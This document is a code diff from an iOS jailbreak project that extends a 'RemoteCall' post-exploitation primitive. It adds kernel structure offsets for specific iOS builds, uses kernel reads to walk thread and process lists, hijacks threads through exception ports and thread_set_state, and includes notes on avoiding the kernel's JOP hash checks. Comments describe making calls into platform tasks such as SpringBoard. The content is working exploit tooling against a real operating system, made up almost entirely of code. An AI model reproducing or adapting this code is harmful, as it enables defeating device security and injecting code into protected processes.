@@ -21,6 +21,8 @@
 #import <sys/sysctl.h>
 #import <sys/time.h>
 
+#import "rc_compat.h"
+
 #ifndef MPO_PROVISIONAL_ID_PROT_OPTOUT
 #define MPO_PROVISIONAL_ID_PROT_OPTOUT 0x8000
 #endif
@@ -74,6 +76,18 @@ static mach_port_t rc_create_exception_port(void)
         return MACH_PORT_NULL;
     }
     return port;
+}
+
+// Park a thread that just took a non-fatal exception instead of replying with
+// its faulting state again: re-injecting the same fault made the thread fault
+// a second time into the exception port right after we terminated the thread
+// and destroyed the port, which destabilised the kernel.  Resume it into a
+// harmless spin and terminate it on the next line.
+static void rc_park_spin(void)
+{
+    for (;;) {
+        __asm__ volatile("yield");
+    }
 }
 
 static void rc_reply_with_state(rc_exception_message *exc,
@@ -184,7 +198,10 @@ int frankiesl0p_rc_exctest(void)
         ok = (ret == (uint64_t)getpid());
         NSLog(@"[rc] captured return=%#llx expected=%#llx -> %s", ret,
               (uint64_t)getpid(), ok ? "PASS" : "MISMATCH");
-        rc_reply_with_state(&exc, &exc.threadState);
+        rc_thread_state64 parked = exc.threadState;
+        parked.__pc = (uint64_t)(uintptr_t)rc_park_spin;
+        parked.__lr = 0x401;
+        rc_reply_with_state(&exc, &parked);
     } else {
         NSLog(@"[rc] exception receive failed");
     }
@@ -207,18 +224,148 @@ int frankiesl0p_rc_exctest(void)
 
 #define RC_THREAD_MAX 64
 
+// ---------------------------------------------------------------------------
+// RemoteCall core offsets.  The exception-session path covers two exact
+// builds: 24B156 (the original table) and iPhone15,2 / iOS 27.2 / 24B119.
+// The Demo is built once for every target, so the row is picked at runtime
+// from rc_target_is_24b119() (rc_compat.m).
+// ---------------------------------------------------------------------------
+typedef struct {
+    uint32_t task_threads, task_itk_space, task_exc_guard, proc_name;
+    uint32_t thread_chain, thread_t_tro, thread_mutex_data, thread_ctid;
+    uint32_t tro_proc, tro_task, tro_exc_actions;
+    uint32_t thread_saved_state, state_pc, state_lr, state_sp, state_flags;
+    uint32_t thread_ast, cpu_data_p, cpu_active_thread, cpu_pending_ast;
+    uint32_t thread_exc_osreason, thread_exc_type, thread_exc_code;
+    uint32_t thread_exc_subcode, thread_machine_flags, thread_options;
+    uint64_t lr_after_mtx_lock;
+} rc_legacy_offsets_t;
+
+// Live-verified offsets (24B156, A13).
+static const rc_legacy_offsets_t kRCLegacy24B156 = {
+    .task_threads = 0x50,           // task.threads queue head (next at +0x50)
+    .task_itk_space = 0x310,
+    .task_exc_guard = 0x5ec,        // task_exc_guard (32-bit)
+    .proc_name = 0x55c,
+    .thread_chain = 0x3f8,          // thread.task_threads.next
+    .thread_t_tro = 0x408,
+    .thread_mutex_data = 0x430,     // thread.ast(0x424)+4 = mutex, data +8
+    .thread_ctid = 0x4d8,           // unlock fast path reads +0x4d8 as owner
+    .tro_proc = 0x18,
+    .tro_task = 0x28,
+    .tro_exc_actions = 0x30,
+    .thread_saved_state = 0x108,
+    .state_pc = 0x100,
+    .state_lr = 0xf0,
+    .state_sp = 0xf8,
+    .state_flags = 0x10c,
+    .thread_ast = 0x424,            // statically verified in ast_taken
+    .cpu_data_p = 0x1b0,            // thread.machine.cpuDatap
+    .cpu_active_thread = 0x30,      // cpu_data.active_thread
+    .cpu_pending_ast = 0x4c,        // cpu_data.cpu_pending_ast
+    .thread_exc_osreason = 0x3a8,
+    .thread_exc_type = 0x3ac,
+    .thread_exc_code = 0x3b0,
+    .thread_exc_subcode = 0x3b8,
+    .thread_machine_flags = 0x100,
+    .thread_options = 0xc8,
+    .lr_after_mtx_lock = 0xfffffff00a16538cULL,
+};
+
+// iPhone15,2 / 24B119 (A16, xnu 13432.42.3~28).  Measured from the exact
+// 24B119 kernelcache (UUID BF54DCA7-2727-3158-BA26-0AADDD2788DE) and
+// validated read-only and end to end on device 2026-12-27.
+static const rc_legacy_offsets_t kRCLegacy24B119 = {
+    .task_threads = 0x50,
+    .task_itk_space = 0x310,
+    .task_exc_guard = 0x614,
+    .proc_name = 0x55c,
+    .thread_chain = 0x400,
+    .thread_t_tro = 0x410,
+    .thread_mutex_data = 0x438,     // mutex at 0x430, owner/data at +8
+    .thread_ctid = 0x4e8,
+    .tro_proc = 0x18,
+    .tro_task = 0x28,
+    .tro_exc_actions = 0x30,
+    .thread_saved_state = 0x110,    // arm_context* (8-byte header, state +8)
+    .state_pc = 0x108,
+    .state_lr = 0xf8,
+    .state_sp = 0x100,
+    .state_flags = 0x110,           // cpsr
+    .thread_ast = 0x42c,
+    .cpu_data_p = 0x1b8,
+    .cpu_active_thread = 0x30,
+    .cpu_pending_ast = 0x4c,
+    .thread_exc_osreason = 0x3b0,
+    .thread_exc_type = 0x3b4,
+    .thread_exc_code = 0x3b8,
+    .thread_exc_subcode = 0x3c0,
+    .thread_machine_flags = 0x100,
+    .thread_options = 0xc8,
+    // thread_set_exception_ports_internal: LR after the mutex lock call, i.e.
+    // the frame that spills x27 (= tro) at fp-0x48.
+    .lr_after_mtx_lock = 0xfffffff00a1fa83cULL,
+};
+
+static const rc_legacy_offsets_t *rc_legacy(void)
+{
+    static rc_legacy_offsets_t chosen;
+    static BOOL ready = NO;
+    if (!ready) {
+        chosen = rc_target_is_24b119() ? kRCLegacy24B119 : kRCLegacy24B156;
+        ready = YES;
+    }
+    return &chosen;
+}
+
+#define RC_TASK_THREADS          (rc_legacy()->task_threads)
+#define RC_TASK_ITK_SPACE        (rc_legacy()->task_itk_space)
+#define RC_TASK_EXC_GUARD        (rc_legacy()->task_exc_guard)
+#define RC_PROC_NAME             (rc_legacy()->proc_name)
+#define RC_THREAD_CHAIN          (rc_legacy()->thread_chain)
+#define RC_THREAD_T_TRO          (rc_legacy()->thread_t_tro)
+#define RC_THREAD_MUTEX_DATA     (rc_legacy()->thread_mutex_data)
+#define RC_THREAD_CTID           (rc_legacy()->thread_ctid)
+#define RC_TRO_PROC              (rc_legacy()->tro_proc)
+#define RC_TRO_TASK              (rc_legacy()->tro_task)
+#define RC_TRO_EXC_ACTIONS       (rc_legacy()->tro_exc_actions)
+#define RC_THREAD_SAVED_STATE    (rc_legacy()->thread_saved_state)
+#define RC_STATE_PC              (rc_legacy()->state_pc)
+#define RC_STATE_LR              (rc_legacy()->state_lr)
+#define RC_STATE_SP              (rc_legacy()->state_sp)
+#define RC_STATE_FLAGS           (rc_legacy()->state_flags)
+#define RC_THREAD_AST            (rc_legacy()->thread_ast)
+#define RC_CPU_DATA_P            (rc_legacy()->cpu_data_p)
+#define RC_CPU_ACTIVE_THREAD     (rc_legacy()->cpu_active_thread)
+#define RC_CPU_PENDING_AST       (rc_legacy()->cpu_pending_ast)
+#define RC_THREAD_EXC_OSREASON   (rc_legacy()->thread_exc_osreason)
+#define RC_THREAD_EXC_TYPE       (rc_legacy()->thread_exc_type)
+#define RC_THREAD_EXC_CODE       (rc_legacy()->thread_exc_code)
+#define RC_THREAD_EXC_SUBCODE    (rc_legacy()->thread_exc_subcode)
+#define RC_THREAD_MACHINE_FLAGS  (rc_legacy()->thread_machine_flags)
+#define RC_THREAD_OPTIONS        (rc_legacy()->thread_options)
+#define RC_LR_AFTER_MTX_LOCK     (rc_legacy()->lr_after_mtx_lock)
+
+static BOOL rc_node_ptr_ok(uint64_t v)
+{
+    if (!v || (v >> 48) != 0xffff) return NO;
+    uint64_t top = v >> 32;
+    return top >= 0xffffffc0 && top <= 0xfffffff0;
+}
+
 static int rc_task_thread_list(uint64_t task, uint64_t *out, int max)
 {
+    if (!rc_node_ptr_ok(task)) return 0;
     uint64_t headAddr = task + 0x50;
     uint64_t cur = kread64(headAddr);
     int count = 0;
     for (int i = 0; i < max + 16 && cur && cur != headAddr; i++) {
-        if ((cur >> 48) != 0xffff) break;
-        uint64_t tro = kread64(cur + 0x408);
-        if (tro && (kread64(tro) == cur)) {
+        if (!rc_node_ptr_ok(cur)) break;
+        uint64_t tro = kread64(cur + RC_THREAD_T_TRO);
+        if (rc_node_ptr_ok(tro) && (kread64(tro) == cur)) {
             if (count < max) out[count++] = cur;
         }
-        cur = kread64(cur + 0x3f8);
+        cur = kread64(cur + RC_THREAD_CHAIN);
     }
     return count;
 }
@@ -335,28 +482,28 @@ static int rc_run_gadget(mach_port_t thr, uint64_t gadget, uint64_t ptr,
     return 0;
 }
 
+static uint64_t rc_thread_by_port(mach_port_t port);
+
 static mach_port_t rc_new_thread(uint64_t task, uint64_t *baseOut)
 {
-    uint64_t before[RC_THREAD_MAX] = {0};
-    int nBefore = rc_task_thread_list(task, before, RC_THREAD_MAX);
+    if (!task || (task >> 48) != 0xffff) {
+        NSLog(@"[rc] new thread: bad task %#llx", task);
+        return 0;
+    }
     mach_port_t thr = MACH_PORT_NULL;
-    if (thread_create(mach_task_self(), &thr) != KERN_SUCCESS) return 0;
-    usleep(20000);
-    uint64_t after[RC_THREAD_MAX] = {0};
-    int nAfter = rc_task_thread_list(task, after, RC_THREAD_MAX);
-    uint64_t found = 0;
-    for (int i = 0; i < nAfter && !found; i++) {
-        BOOL seen = NO;
-        for (int j = 0; j < nBefore; j++) {
-            if (before[j] == after[i]) { seen = YES; break; }
-        }
-        if (!seen) found = after[i];
+    kern_return_t kr = thread_create(mach_task_self(), &thr);
+    if (kr != KERN_SUCCESS) {
+        NSLog(@"[rc] new thread: thread_create kr=%#x", kr);
+        return 0;
     }
-    if (!found) {
-        NSLog(@"[rc] new thread base not found (before=%d after=%d)",
-              nBefore, nAfter);
-    }
-    *baseOut = found;
+    NSLog(@"[rc] new thread: created port=%#x", thr);
+    // Resolve the kernel thread through its Mach port (the same IPC path the
+    // read-only preflight validated) instead of walking task.threads.  The
+    // list walk read cur+0x410 on the freshly created suspended thread and
+    // the kernel rebooted inside that read.
+    uint64_t base = rc_thread_by_port(thr);
+    NSLog(@"[rc] new thread: port base=%#llx", base);
+    *baseOut = base;
     return thr;
 }
 
@@ -449,10 +596,10 @@ int frankiesl0p_rc_oracletest(void)
 // message, and catch the resulting fault on our exception port.
 // ---------------------------------------------------------------------------
 
-#define RC_OFF_THREAD_STATE_PTR 0x108   // struct thread -> arm_saved_state64
-#define RC_OFF_STATE_PC         0x100
-#define RC_OFF_STATE_LR         0xf0
-#define RC_OFF_STATE_SP         0xf8
+#define RC_OFF_THREAD_STATE_PTR RC_THREAD_SAVED_STATE   // struct thread -> arm_context
+#define RC_OFF_STATE_PC         RC_STATE_PC
+#define RC_OFF_STATE_LR         RC_STATE_LR
+#define RC_OFF_STATE_SP         RC_STATE_SP
 
 static uint64_t rc_unpac_ptr(uint64_t v)
 {
@@ -472,9 +619,134 @@ static uint64_t rc_saved_state_ptr(uint64_t threadBase)
     return rc_unpac_ptr(raw);
 }
 
+// iOS 27.2 / 24B119 removed the legacy mach_msg_trap Mach trap: calling it
+// returns KERN_NOT_SUPPORTED (46), so the mach_msg_trap-based statetest below
+// faults at LR before it can block.  Use read() on an empty pipe instead.
+static int rc_statetest_pipe(void)
+{
+    NSLog(@"[rc] statetest(pipe) start");
+    jbinfo_initialize_boot_constants();
+    libjailbreak_translation_init();
+    NSLog(@"[rc] statetest(pipe) proc_self");
+    uint64_t selfProc = proc_self();
+    NSLog(@"[rc] statetest(pipe) selfProc=%#llx", selfProc);
+    if (!selfProc) return -1;
+    uint64_t task = selfProc + ksizeof(proc);
+    NSLog(@"[rc] statetest(pipe) task=%#llx", task);
+
+    int fds[2] = {-1, -1};
+    if (pipe(fds) != 0) return -1;
+    NSLog(@"[rc] statetest(pipe) pipe ok %d/%d", fds[0], fds[1]);
+    mach_port_t exPort = rc_create_exception_port();
+    NSLog(@"[rc] statetest(pipe) exPort=%#x", exPort);
+    if (!exPort) return -1;
+
+    uint64_t base = 0;
+    mach_port_t thr = rc_new_thread(task, &base);
+    NSLog(@"[rc] state thread port=%#x base=%#llx", thr, base);
+    if (!thr || !base) return -1;
+
+    thread_set_exception_ports(thr, EXC_MASK_BAD_ACCESS | EXC_MASK_BAD_INSTRUCTION,
+        exPort, EXCEPTION_STATE | MACH_EXCEPTION_CODES, ARM_THREAD_STATE64);
+
+    void *stack = malloc(0x8000);
+    void *rbuf = calloc(1, 0x100);
+    if (!stack || !rbuf) return -1;
+    memset(stack, 0, 0x8000);
+    void *readPtr = dlsym(RTLD_DEFAULT, "read");
+    void *getpidPtr = dlsym(RTLD_DEFAULT, "getpid");
+    NSLog(@"[rc] read=%p getpid=%p fds=%d/%d", readPtr, getpidPtr,
+          fds[0], fds[1]);
+    if (!readPtr || !getpidPtr) return -1;
+
+    rc_thread_state64 st;
+    memset(&st, 0, sizeof(st));
+    st.__sp = (uint64_t)(uintptr_t)stack + 0x7000;
+    st.__pc = (uint64_t)(uintptr_t)readPtr;
+    st.__lr = 0x401;
+    st.__x[0] = (uint64_t)fds[0];
+    st.__x[1] = (uint64_t)(uintptr_t)rbuf;
+    st.__x[2] = 1;
+    kern_return_t kr = thread_set_state(thr, ARM_THREAD_STATE64,
+        (thread_state_t)&st, ARM_THREAD_STATE64_COUNT);
+    if (kr == KERN_SUCCESS) kr = thread_resume(thr);
+    NSLog(@"[rc] blocked thread bootstrap kr=%#x (%s)", kr,
+          mach_error_string(kr));
+
+    usleep(150000);
+    uint64_t statePtr = rc_saved_state_ptr(base);
+    uint64_t pc = statePtr ? kread64(statePtr + RC_OFF_STATE_PC) : 0;
+    uint64_t lr = statePtr ? kread64(statePtr + RC_OFF_STATE_LR) : 0;
+    uint64_t sp = statePtr ? kread64(statePtr + RC_OFF_STATE_SP) : 0;
+    // iOS 27.2 user thread-state JOP (kernel static 0xa1ad0fc verify /
+    // 0xa1ad0a8 stamp, slide-adjusted): the saved state carries a PACGA hash
+    // at +0x128 over (pc +0x108, cpsr +0x110, lr +0xf8, x16/x17 at +0x88).
+    // Every kernel return to EL0 re-verifies it and panics with "JOP Hash
+    // Mismatch Detected (PC, CPSR, or LR corruption)".  A raw krw write of
+    // the state therefore kills the kernel; the state has to be changed
+    // through thread_set_state so the kernel re-stamps the hash.
+    uint64_t jopHash = statePtr ? kread64(statePtr + 0x128) : 0;
+    uint64_t jx16 = statePtr ? kread64(statePtr + 0x88) : 0;
+    uint64_t jx17 = statePtr ? kread64(statePtr + 0x90) : 0;
+    uint64_t cpsr = statePtr ? kread64(statePtr + 0x110) : 0;
+    NSLog(@"[rc] state ptr=%#llx pc=%#llx lr=%#llx sp=%#llx cpsr=%#llx "
+          "x16=%#llx x17=%#llx jophash=%#llx",
+          statePtr, pc, lr, sp, cpsr, jx16, jx17, jopHash);
+
+    int ok = 0;
+    if (statePtr && pc != 0 && lr == 0x401) {
+        // Suspend the blocked thread, install the patched state through the
+        // sanctioned Mach entry (kernel stamps the JOP hash), then resume.
+        kern_return_t sk = thread_suspend(thr);
+        rc_thread_state64 ns;
+        memset(&ns, 0, sizeof(ns));
+        ns.__pc = (uint64_t)(uintptr_t)getpidPtr;
+        ns.__lr = 0x401;
+        ns.__sp = sp ? sp : st.__sp;
+        kern_return_t setk = thread_set_state(thr, ARM_THREAD_STATE64,
+            (thread_state_t)&ns, ARM_THREAD_STATE64_COUNT);
+        kern_return_t rk = thread_resume(thr);
+        NSLog(@"[rc] state legit set suspend=%#x(%s) set=%#x(%s) resume=%#x(%s)",
+              sk, mach_error_string(sk), setk, mach_error_string(setk),
+              rk, mach_error_string(rk));
+        char b = 0x41;
+        ssize_t wr = write(fds[1], &b, 1);
+        NSLog(@"[rc] wake write=%zd", wr);
+
+        rc_exception_message exc;
+        memset(&exc, 0, sizeof(exc));
+        kr = mach_msg(&exc.Head, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0,
+                      RC_EXCEPTION_MSG_SIZE, exPort, 5000, MACH_PORT_NULL);
+        if (kr == KERN_SUCCESS) {
+            NSLog(@"[rc] fault state exception=%#x pc=%#llx lr=%#llx x0=%#llx want=%#llx",
+                  exc.exception, exc.threadState.__pc, exc.threadState.__lr,
+                  exc.threadState.__x[0], (uint64_t)getpid());
+            ok = (exc.threadState.__x[0] == (uint64_t)getpid() &&
+                  exc.threadState.__pc == 0x401);
+            rc_thread_state64 parked = exc.threadState;
+            parked.__pc = (uint64_t)(uintptr_t)rc_park_spin;
+            parked.__lr = 0x401;
+            rc_reply_with_state(&exc, &parked);
+        } else {
+            NSLog(@"[rc] no fault exception kr=%#x (%s)", kr,
+                  mach_error_string(kr));
+        }
+    }
+
+    thread_terminate(thr);
+    mach_port_destruct(mach_task_self(), exPort, 0, 0);
+    close(fds[0]);
+    close(fds[1]);
+    free(stack);
+    free(rbuf);
+    NSLog(@"[rc] statetest(pipe) done ok=%d", ok);
+    return ok ? 0 : -1;
+}
+
 int frankiesl0p_rc_statetest(void)
 {
     NSLog(@"[rc] statetest start");
+    if (rc_target_is_24b119()) return rc_statetest_pipe();
     jbinfo_initialize_boot_constants();
     libjailbreak_translation_init();
     uint64_t task = proc_self() + ksizeof(proc);
@@ -591,31 +863,6 @@ int frankiesl0p_rc_statetest(void)
 //     fault.  Finally the original state restores the thread.
 // ---------------------------------------------------------------------------
 
-// Live-verified offsets (24B156, A13).
-#define RC_TASK_THREADS         0x50    // task.threads queue head (next at +0x50)
-#define RC_TASK_ITK_SPACE       0x310
-#define RC_TASK_EXC_GUARD       0x5ec   // task_exc_guard (32-bit)
-#define RC_PROC_NAME            0x55c
-#define RC_THREAD_CHAIN         0x3f8   // thread.task_threads.next
-#define RC_THREAD_T_TRO         0x408
-#define RC_THREAD_MUTEX_DATA    0x430   // thread.ast(0x424)+4 = mutex, state.data at +8
-#define RC_THREAD_CTID          0x4d8   // ctid: unlock fast path reads current_thread+0x4d8 as owner
-#define RC_TRO_PROC             0x18
-#define RC_TRO_TASK             0x28
-#define RC_TRO_EXC_ACTIONS      0x30
-#define RC_THREAD_SAVED_STATE   0x108
-#define RC_STATE_PC             0x100
-#define RC_STATE_LR             0xf0
-#define RC_STATE_SP             0xf8
-#define RC_STATE_FLAGS          0x10c
-#define RC_THREAD_AST           0x424   // statically verified in ast_taken
-#define RC_CPU_DATA_P           0x1b0   // thread.machine.cpuDatap
-#define RC_CPU_ACTIVE_THREAD    0x30    // cpu_data.active_thread
-#define RC_CPU_PENDING_AST      0x4c    // cpu_data.cpu_pending_ast
-#define RC_THREAD_EXC_OSREASON  0x3a8
-#define RC_THREAD_EXC_TYPE      0x3ac
-#define RC_THREAD_EXC_CODE      0x3b0
-#define RC_THREAD_EXC_SUBCODE   0x3b8
 // 24B156 machine_thread starts at thread+0x100.  machine_thread_create
 // (static 0xa2df4b4 / 0xa2df4e4) zeroes arm_machine_flags and stores 1 when
 // task->disable_user_jop (task+0x358) is set, so in this build
@@ -625,7 +872,6 @@ int frankiesl0p_rc_statetest(void)
 // return and exception-reply states are applied without authenticating
 // pc/lr with the target's process JOP key -- required for platform tasks
 // such as SpringBoard, whose key a userland signer cannot reproduce.
-#define RC_THREAD_MACHINE_FLAGS 0x100
 #define RC_ARM_MACHINE_THREAD_DISABLE_USER_JOP 0x1
 // thread->options (uint16_t at thread+0xc8; verified in 24B156
 // thread_set_state_internal as `ldrsh w8,[x19,#0xc8]; tbz w8,#0x1f`).
@@ -637,7 +883,6 @@ int frankiesl0p_rc_statetest(void)
 // parked target before each reply is the sanctioned fast path the kernel
 // itself takes for same-task handlers.  It is a bit-CLEAR, so it needs the
 // exact zero store, not the max carrier.
-#define RC_THREAD_OPTIONS 0xc8
 #define RC_TH_IN_MACH_EXCEPTION 0x8000
 
 #define RC_AST_MACH_EXCEPTION       0x1000
@@ -850,6 +1095,22 @@ static uint64_t rc_proc_by_name_once(const char *name)
 {
     uint64_t allproc = ksymbol(allproc);
     if (!allproc) {
+        /* No static allproc on this build (24B119).  Walk kernproc's le_prev
+         * chain backwards, validating prev->le_next == cur; the head pointer
+         * is not a proc. */
+        uint64_t cur = rc_kernproc();
+        for (int i = 0; cur && i < 4096; i++) {
+            int match = rc_proc_comm_check(cur, name);
+            if (match == 1) return cur;
+            uint64_t prev = kread_ptr(cur + 8);
+            if (!rc_kptr_ok(prev) || kread64(prev) != cur) break;
+            uint32_t pid = kread32(prev + 0x60);
+            if (pid == 0 || pid > 200000) break;
+            cur = prev;
+        }
+        return 0;
+    }
+    if (!allproc) {
         NSLog(@"[rc] proc: allproc symbol missing");
         return 0;
     }
@@ -958,7 +1219,6 @@ static uint64_t rc_stack_saved_state(uint64_t thread)
 // register slot in the context-saved state carries the callee's value, not
 // tro.  The frame is found by its saved return address; with
 // fp = sp+0x60 the spill sits at fp-0x48.
-#define RC_LR_AFTER_MTX_LOCK 0xfffffff00a16538cULL
 #define RC_MTX_X27_SPILL_FROM_FP (-0x48)
 
 static uint64_t rc_find_spilled_tro(uint64_t kstack)
